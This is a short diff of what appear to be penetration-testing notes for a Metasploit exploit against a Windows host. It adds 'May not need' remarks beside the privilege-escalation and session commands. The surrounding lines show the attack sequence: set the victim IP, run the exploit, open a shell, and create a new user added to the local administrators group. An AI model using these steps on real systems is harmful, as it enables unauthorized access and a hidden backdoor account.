@@ -20,9 +20,9 @@ Exploit
 * show options
 * set RHOST victim_ip
 * run
-* getsystem <====== Escalate
-* getuid <========Get current privilege
-* sessions 1
+* getsystem <====== Escalate <====== May not need
+* getuid <========Get current privilege <====== May not need
+* sessions 1 <====== May not need
 * shell
 * C:\WINNT\system32>net user newuser newpass /add
 * C:\WINNT\system32>net localgroup administrators newuser /add
